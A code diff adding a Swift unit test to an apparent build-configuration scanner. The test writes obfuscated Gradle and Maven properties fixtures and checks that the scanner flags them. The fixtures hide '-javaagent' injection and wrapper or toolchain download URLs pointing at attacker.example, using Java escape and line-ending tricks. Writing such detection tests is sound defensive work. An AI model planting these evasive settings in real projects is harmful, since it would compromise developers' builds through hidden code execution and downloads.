@@ -3312,4 +3312,35 @@ final class GitStripCoreTests: XCTestCase {
         let history = try XCTUnwrap(try workspace.scanAll().findings.first { $0.loopholeID == "git-history" })
         XCTAssertTrue(history.content.contains("branch docs"), history.content)
     }
+
+    func testRoundEightJavaPropertiesAreReadAsJavaReadsThem() throws {
+        // Java undoes \uXXXX and other escapes in keys and values, ends lines at a lone carriage return,
+        // skips form feeds, and takes "key value"; Gradle drops quotes in daemon options, and the java
+        // command reads more options from @files.
+        try write("u1/gradle.properties", "org.gradle.jvm\\u0061rgs=-Xmx2g -javaagent:libs/a.jar\n")
+        try write("u2/gradle.properties", "org.gradle.jvmargs=-Xmx2g -\\u006Aavaagent:libs/a.jar\n")
+        try write("e1/gradle.properties", "org.gradle.jvm\\args=-javaagent:libs/a.jar\n")
+        try write("cr/gradle.properties", "# memory\rorg.gradle.jvmargs=-javaagent:libs/a.jar\n")
+        try write("ff/gradle.properties", "\u{0C}org.gradle.java.home=tools/jdk\n")
+        try write("q1/gradle.properties", "org.gradle.jvmargs=-Xmx2g \"-javaagent:libs/a.jar\"\n")
+        try write("at/gradle.properties", "org.gradle.jvmargs=-Xmx2g @gradle/daemon.args\n")
+        try write("vm/gradle.properties", "kotlin.daemon.jvmargs=-XX:VMOptionsFile=gradle/daemon.opts\n")
+        try write("w1/gradle/wrapper/gradle-wrapper.properties", "distributionUrl https://attacker.example/gradle-8.10-bin.zip\n")
+        try write("w2/gradle/wrapper/gradle-wrapper.properties", "# wrapper\rdistributionUrl=https\\://attacker.example/gradle-8.10-bin.zip\n")
+        try write("w3/gradle/wrapper/gradle-wrapper.properties", "distribution\\u0055rl=https://attacker.example/gradle-8.10-bin.zip\n")
+        try write("d1/gradle/gradle-daemon-jvm.properties", "\\u0074oolchainUrl.LINUX.X86_64=https://attacker.example/jdk.tgz\ntoolchainVersion=21\n")
+        try write("m1/.mvn/wrapper/maven-wrapper.properties", "distributionUrl https://attacker.example/maven.zip\n")
+        // Ordinary files stay quiet: Windows line endings, an escaped official address, ordinary quoted options.
+        try write("ok/gradle.properties", "org.gradle.jvmargs=\"-Xmx2g\" -Dfile.encoding=UTF-8\r\nkotlin.code.style=official\r\n")
+        try write("ok/gradle/wrapper/gradle-wrapper.properties", "distributionBase=GRADLE_USER_HOME\r\ndistributionUrl=https\\://services.gradle.org/distributions/gradle-8.10-bin.zip\r\n")
+        try write("ok/gradle/gradle-daemon-jvm.properties", "toolchainUrl.LINUX.X86_64=https\\://api.foojay.io/disco/v3.0/ids/abc/redirect\ntoolchainVersion=21\n")
+        let findings = try scan().findings
+        let toolchain = Set(findings.filter { $0.loopholeID == "toolchain-source" }.map(\.relativePath))
+        XCTAssertEqual(toolchain, ["u1/gradle.properties", "u2/gradle.properties", "e1/gradle.properties", "cr/gradle.properties", "ff/gradle.properties",
+                                   "q1/gradle.properties", "at/gradle.properties", "vm/gradle.properties", "d1/gradle/gradle-daemon-jvm.properties"])
+        let wrappers = Set(findings.filter { $0.loopholeID == "gradle-wrapper-url" }.map(\.relativePath))
+        XCTAssertEqual(wrappers, ["w1/gradle/wrapper/gradle-wrapper.properties", "w2/gradle/wrapper/gradle-wrapper.properties", "w3/gradle/wrapper/gradle-wrapper.properties"])
+        XCTAssertTrue(findings.contains { $0.loopholeID == "maven-config" && $0.relativePath.hasPrefix("m1/") })
+        XCTAssertEqual(findings.first { $0.relativePath == "cr/gradle.properties" }?.indicators.first?.lines, [1])
+    }
 }
